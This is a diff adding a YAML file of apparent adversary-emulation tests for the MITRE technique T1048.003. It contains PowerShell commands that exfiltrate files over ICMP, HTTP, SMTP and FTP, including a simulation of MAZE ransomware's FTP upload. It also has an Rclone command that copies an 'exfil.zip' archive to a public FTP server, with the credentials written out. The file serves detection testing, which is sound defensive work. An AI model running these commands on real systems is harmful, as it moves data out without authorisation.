@@ -1,0 +1,156 @@
+technique_id: T1048.003
+name: 'Exfiltration Over Alternative Protocol: Exfiltration Over Unencrypted/Obfuscated
+  Non-C2 Protocol'
+platform: windows
+tests:
+- name: Exfiltration Over Alternative Protocol - ICMP
+  description: 'Exfiltration of specified file over ICMP protocol.
+
+
+    Upon successful execution, powershell will utilize ping (icmp) to exfiltrate notepad.exe
+    to a remote address (default 127.0.0.1). Results will be via stdout.'
+  command: '$ping = New-Object System.Net.Networkinformation.ping; foreach($Data in
+    Get-Content -Path #{input_file} -Encoding Byte -ReadCount 1024) { $ping.Send("#{ip_address}",
+    1500, $Data) }
+
+    '
+  cleanup: ''
+  input_arguments:
+    input_file:
+      description: Path to file to be exfiltrated.
+      type: path
+      default: C:\Windows\System32\notepad.exe
+    ip_address:
+      description: Destination IP address where the data should be sent.
+      type: string
+      default: 127.0.0.1
+- name: Exfiltration Over Alternative Protocol - HTTP
+  description: 'Exfiltration of specified file over HTTP.
+
+    Upon successful execution, powershell will invoke web request using POST method
+    to exfiltrate notepad.exe to a remote address (default http://127.0.0.1). Results
+    will be via stdout.'
+  command: '$content = Get-Content #{input_file}
+
+    Invoke-WebRequest -Uri #{ip_address} -Method POST -Body $content
+
+    '
+  cleanup: ''
+  input_arguments:
+    input_file:
+      description: Path to file to exfiltrate
+      type: path
+      default: C:\Windows\System32\notepad.exe
+    ip_address:
+      description: Destination IP address where the data should be sent
+      type: string
+      default: http://127.0.0.1
+- name: Exfiltration Over Alternative Protocol - SMTP
+  description: 'Exfiltration of specified file over SMTP.
+
+    Upon successful execution, powershell will send an email with attached file to
+    exfiltrate to a remote address. Results will be via stdout.'
+  command: 'Send-MailMessage -From #{sender} -To #{receiver} -Subject "T1048.003 Atomic
+    Test" -Attachments #{input_file} -SmtpServer #{smtp_server}
+
+    '
+  cleanup: ''
+  input_arguments:
+    input_file:
+      description: Path to file to exfiltrate
+      type: path
+      default: C:\Windows\System32\notepad.exe
+    sender:
+      description: The email address of the sender
+      type: string
+      default: test@corp.com
+    receiver:
+      description: The email address of the receiver
+      type: string
+      default: test@corp.com
+    smtp_server:
+      description: SMTP server to use for email transportation
+      type: string
+      default: 127.0.0.1
+- name: MAZE FTP Upload
+  description: "This test simulates MAZE's ransomware's ability to exfiltrate data\
+    \ via FTP.\nUpon successful execution, all 7z files within the %windir%\\temp\
+    \ directory will be uploaded to a remote FTP server. \nReference: https://www.mandiant.com/resources/tactics-techniques-procedures-associated-with-maze-ransomware-incidents"
+  command: '$Dir_to_copy = "$env:windir\temp"
+
+    $ftp = "ftp://#{ftp_server}/"
+
+    $web_client = New-Object System.Net.WebClient
+
+    $web_client.Credentials = New-Object System.Net.NetworkCredential(''#{username}'',
+    ''#{password}'')
+
+    if (test-connection -count 1 -computername "#{ftp_server}" -quiet)
+
+    {foreach($file in (dir $Dir_to_copy "*.7z"))
+
+    {echo "Uploading $file..."
+
+    $uri = New-Object System.Uri($ftp+$file.name)
+
+    $web_client.UploadFile($uri, $file.FullName)}}
+
+    else
+
+    {echo "FTP Server Unreachable. Please verify the server address in input args
+    and try again."}
+
+    '
+  cleanup: "$ftp = \"ftp://#{ftp_server}/\"\ntry {foreach ($file in (dir \"$env:windir\\\
+    temp\" \"*.7z\"))\n{$uri = New-Object System.Uri($ftp+$file.name)\n $ftp_del =\
+    \ [System.Net.FtpWebRequest]::create($uri)\n $ftp_del.Credentials = New-Object\
+    \ System.Net.NetworkCredential('#{username}','#{password}')\n $ftp_del.Method\
+    \ = [System.Net.WebRequestMethods+Ftp]::DeleteFile\n $ftp_del.GetResponse()}}\
+    \ catch{}\n"
+  input_arguments:
+    ftp_server:
+      description: FTP Server address
+      type: string
+      default: 127.0.0.1
+    username:
+      description: Username for FTP server login
+      type: string
+      default: null
+    password:
+      description: Password for FTP server login
+      type: string
+      default: null
+- name: Exfiltration Over Alternative Protocol - FTP - Rclone
+  description: 'Rclone may be used by an adversary to exfiltrate data to a publicly
+    hosted FTP server.
+
+    [Reference](https://thedfirreport.com/2021/03/29/sodinokibi-aka-revil-ransomware/)'
+  command: '$rclone_bin = Get-ChildItem C:\Users\Public\Downloads\ -Recurse -Include
+    "rclone.exe" | Select-Object -ExpandProperty FullName
+
+    $exfil_pack = Get-ChildItem C:\Users\Public\Downloads\ -Recurse -Include "exfil.zip"
+    | Select-Object -ExpandProperty FullName
+
+    &$rclone_bin config create ftpserver "ftp" "host" #{ftp_server} "port" #{ftp_port}
+    "user" #{ftp_user} "pass" #{ftp_pass}
+
+    &$rclone_bin copy --max-age 2y $exfil_pack ftpserver --bwlimit 2M -q --ignore-existing
+    --auto-confirm --multi-thread-streams 12 --transfers 12 -P --ftp-no-check-certificate'
+  cleanup: ''
+  input_arguments:
+    ftp_server:
+      description: Your own ftp server
+      type: string
+      default: ftp.dlptest.com
+    ftp_pass:
+      description: Your FTP user's password
+      type: string
+      default: rNrKYTX9g7z3RgJRmxWuGHbeu
+    ftp_user:
+      description: Your FTP username
+      type: string
+      default: dlpuser
+    ftp_port:
+      description: Your FTP's port
+      type: integer
+      default: '21'
